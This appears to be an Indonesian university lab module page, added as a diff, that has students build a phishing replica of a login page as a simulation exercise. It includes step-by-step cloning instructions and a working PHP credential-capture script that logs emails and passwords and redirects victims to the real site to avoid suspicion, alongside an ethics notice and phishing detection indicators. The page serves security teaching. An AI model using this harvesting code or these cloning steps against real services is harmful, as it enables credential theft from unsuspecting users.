@@ -1,0 +1,155 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Modul Praktikum: Analisis & Pembuatan Web Tiruan (Phishing)</title>
+    <script src="https://cdn.jsdelivr.net/npm/@tailwindcss/browser@4"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+</head>
+<body class="bg-gray-50 text-gray-800 font-sans min-height-screen flex flex-col justify-between">
+
+    <header class="bg-slate-900 text-white shadow-md sticky top-0 z-50">
+        <div class="max-w-7xl mx-auto px-4 py-4 flex flex-col sm:flex-row justify-between items-center gap-4">
+            <div class="flex items-center gap-3">
+                <div class="bg-red-600 p-2 rounded-lg text-white animate-pulse">
+                    <i class="fa-solid : fa-triangle-exclamation text-xl"></i>
+                </div>
+                <div>
+                    <h1 class="text-xl font-bold tracking-tight">Praktikum Keamanan Siber</h1>
+                    <p class="text-xs text-slate-400">Rekayasa Web Tiruan (Phishing Simulation)</p>
+                </div>
+            </div>
+            
+            <a href="index_keamanan_informasi.html" class="inline-flex items-center gap-2 bg-blue-600 hover:bg-blue-700 text-white px-5 py-2.5 rounded-lg font-medium text-sm transition-all duration-200 transform hover:scale-105 shadow-md">
+                <i class="fa-solid : fa-house"></i>
+                Kembali ke Web Utama
+            </a>
+        </div>
+    </header>
+
+    <main class="max-w-7xl mx-auto px-4 py-8 flex-grow w-full">
+        
+        <div class="bg-amber-50 border-l-4 border-amber-500 p-4 rounded-r-xl mb-8 shadow-sm">
+            <div class="flex gap-3">
+                <i class="fa-solid : fa-shield-halved text-amber-600 text-xl mt-0.5"></i>
+                <div>
+                    <h3 class="font-semibold text-amber-950">Ethical Hacking & Academic Notice</h3>
+                    <p class="text-sm text-amber-900 mt-1">
+                        Praktikum ini bertujuan untuk memahami mekanisme serangan *Credential Harvesting* agar mahasiswa mampu merancang sistem pertahanan web yang valid. <strong>Dilarang keras</strong> menyalahgunakan kode hasil praktikum ini di luar lingkungan laboratorium!
+                    </p>
+                </div>
+            </div>
+        </div>
+
+        <div class="grid grid-cols-1 lg:grid-cols-3 gap-8">
+            
+            <div class="lg:col-span-2 space-y-6">
+                
+                <div class="bg-white rounded-2xl p-6 shadow-sm border border-gray-100">
+                    <h2 class="text-lg font-bold text-gray-900 flex items-center gap-2 border-b border-gray-100 pb-3 mb-4">
+                        <i class="fa-solid : fa-list-check text-blue-600"></i>
+                        Instruksi Tugas Mahasiswa
+                    </h2>
+                    <p class="text-gray-600 text-sm mb-4 leading-relaxed">
+                        Setiap mahasiswa diwajibkan membangun sebuah replika halaman login (Web Tiruan/Phishing) secara lokal menggunakan HTML, CSS, dan backend penampung data (PHP/Node.js) untuk mensimulasikan bagaimana data sensitif dicuri.
+                    </p>
+                    
+                    <div class="space-y-4">
+                        <div class="flex gap-4 p-3 rounded-xl hover:bg-gray-50 transition-colors">
+                            <div class="w-8 h-8 rounded-full bg-blue-100 text-blue-600 flex items-center justify-center font-bold shrink-0">1</div>
+                            <div>
+                                <h4 class="font-semibold text-sm text-gray-900">Pilih Target</h4>
+                                <p class="text-xs text-gray-500 mt-0.5">Pilih platform populer yang akan di buatkan web tiruannya (Contoh: Login SIAKAD, Media Sosial, atau Layanan Email).</p>
+                            </div>
+                        </div>
+                        <div class="flex gap-4 p-3 rounded-xl hover:bg-gray-50 transition-colors">
+                            <div class="w-8 h-8 rounded-full bg-blue-100 text-blue-600 flex items-center justify-center font-bold shrink-0">2</div>
+                            <div>
+                                <h4 class="font-semibold text-sm text-gray-900">Duplikasi Interface (Front-End)</h4>
+                                <p class="text-xs text-gray-500 mt-0.5">Gunakan teknik Inspect Element untuk menyalin struktur HTML dan CSS agar semirip mungkin dengan aslinya atau buat sendiri.</p>
+                                <p class="text-xs text-gray-500 mt-0.5">Di tampilan dasboard tampilkan tulisan praktikum, nama mahasiswa, nim dan nama dosen</p>
+                            </div>
+                        </div>
+                        <div class="flex gap-4 p-3 rounded-xl hover:bg-gray-50 transition-colors">
+                            <div class="w-8 h-8 rounded-full bg-blue-100 text-blue-600 flex items-center justify-center font-bold shrink-0">3</div>
+                            <div>
+                                <h4 class="font-semibold text-sm text-gray-900">Modifikasi Form Action</h4>
+                                <p class="text-xs text-gray-500 mt-0.5">Ubah rute pengiriman form menuju file backend lokal (misal: <code class="bg-gray-100 px-1 py-0.5 rounded text-red-600">login.php</code>) untuk menyimpan input username & password ke dalam file teks atau database.</p>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="bg-white rounded-2xl p-6 shadow-sm border border-gray-100">
+                    <h2 class="text-lg font-bold text-gray-900 flex items-center gap-2 border-b border-gray-100 pb-3 mb-4">
+                        <i class="fa-solid : fa-code text-emerald-600"></i>
+                        Contoh Struktur Logika (Backend Penangkap)
+                    </h2>
+                    <p class="text-gray-600 text-sm mb-3">
+                        Berikut adalah contoh logika dasar <code class="text-emerald-600 font-mono">capture.php</code> yang digunakan untuk menangkap data parameter dari form tiruan:
+                    </p>
+                    <div class="bg-slate-900 rounded-xl p-4 text-sm font-mono text-emerald-400 overflow-x-auto shadow-inner">
+<pre>&lt;?php
+// Menangkap data dari form tiruan
+$email = $_POST['email'];
+$password = $_POST['password'];
+
+// Menyimpan data ke file text (Simulasi Pencurian)
+$file = fopen("hasil_sadap.txt", "a");
+fwrite($file, "Email: " . $email . " | Pass: " . $password . "\n");
+fclose($file);
+
+// Mengalihkan korban ke website asli agar tidak curiga
+header("Location: https://siakad.kampus.ac.id");
+exit();
+?&gt;</pre>
+                    </div>
+                </div>
+            </div>
+
+            <div class="space-y-6">
+                <div class="bg-gradient-to-br from-slate-800 to-slate-950 text-white rounded-2xl p-6 shadow-md">
+                    <h3 class="font-bold text-md border-b border-slate-700 pb-3 mb-4 flex items-center gap-2">
+                        <i class="fa-solid : fa-magnifying-glass-chart text-red-400"></i>
+                        Indikator Deteksi Phishing
+                    </h3>
+                    <p class="text-xs text-slate-300 mb-4 leading-relaxed">
+                        Ajarkan mahasiswa Anda untuk mengecek aspek berikut pada web buatan mereka untuk memahami indikator kejahatan siber:
+                    </p>
+                    <ul class="space-y-2 text-xs text-slate-200">
+                        <li class="flex items-center gap-2">
+                            <i class="fa-solid : fa-circle-xmark text-red-500"></i> Domain Palsu / Typosquatting
+                        </li>
+                        <li class="flex items-center gap-2">
+                            <i class="fa-solid : fa-circle-xmark text-red-500"></i> SSL/TLS Certificate Tidak Valid (HTTP)
+                        </li>
+                        <li class="flex items-center gap-2">
+                            <i class="fa-solid : fa-circle-xmark text-red-500"></i> Form Action mengarah ke IP/Server Asing
+                        </li>
+                    </ul>
+                </div>
+
+                <div class="bg-white rounded-2xl p-6 shadow-sm border border-gray-100 text-center">
+                    <div class="w-12 h-12 rounded-full bg-blue-50 text-blue-600 flex items-center justify-center mx-auto mb-3">
+                        <i class="fa-solid : fa-upload text-xl"></i>
+                    </div>
+                    <h3 class="font-bold text-gray-900 text-base">Sudah Menyelesaikan Web Tiruan?</h3>
+                    <p class="text-xs text-gray-500 mt-1 mb-4">Kumpulkan laporan praktikum, file HTML, dan hasil capture (.txt) dalam bentuk ZIP.</p>
+                    <div class="action-buttons">
+                        <a href="https://bit.ly/4aenWcS" target="_blank" class="btn-submit">> Klik Untuk Unggah Hasil Praktikum</a>
+                    </div>
+                </div>
+            </div>
+
+        </div>
+    </main>
+
+    <footer class="bg-white border-t border-gray-200 mt-12 py-4">
+        <div class="max-w-7xl mx-auto px-4 text-center text-xs text-gray-500">
+            &copy; 2026 Laboratorium Komputer & Jaringan. All Rights Reserved.
+        </div>
+    </footer>
+
+</body>
+</html>
